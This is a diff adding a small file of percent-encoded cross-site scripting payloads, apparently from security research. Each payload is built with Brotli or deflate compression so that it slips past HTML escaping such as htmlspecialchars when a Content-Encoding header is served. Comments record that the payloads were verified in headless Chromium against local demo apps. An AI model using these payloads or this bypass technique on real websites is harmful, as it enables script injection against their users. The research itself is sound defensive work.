@@ -1,0 +1,10 @@
+# Known-good payloads (percent-encoded). Verified in Chromium 160 (headless) with alert('1') firing.
+
+# brotli_xss.py --seed 1  ->  <script>alert(1)</script>, 43 bytes, no < > " ' &
+# Use with an injected/served "Content-Encoding: br" when the reflection is the FIRST thing in the body
+# and the escaping leaves bytes >= 0x80 alone (vuln_ce_app.py: http://127.0.0.1:8793/r?q=<payload>&h=Content-Encoding:%20br).
+%13%18%00p%04%14U%F4%7B%E5k%D0O%E4%FA%83A%C7%80%1D%85%CB%A8%2A%B0_%BE%BF%F7%EF%E3%F3%FE%EF%9A%1E~%BE%BF%F7%EF%E3%03
+
+# deflate_xss.py --probe 'http://127.0.0.1:8794/json_compact.php?x={X}'  ->  90 bytes, all <= 0x7E, survives htmlspecialchars
+# Page: demo/php/json_compact.php   {"data":"<?=htmlspecialchars($_GET['x'])?>"}  with Content-Encoding: deflate
+L-Xp%60A~%5EI~zzNj~%5EjQQ~QJjIbfNq~%5EN~bJqrQfAIbNjQI~Aj%5ER~JeqYzfnzqQ2P%1EH%23d%11r6%40%05%0A%40%15%0AP%23m%13A%06h%18j%2A%2CX%60%07
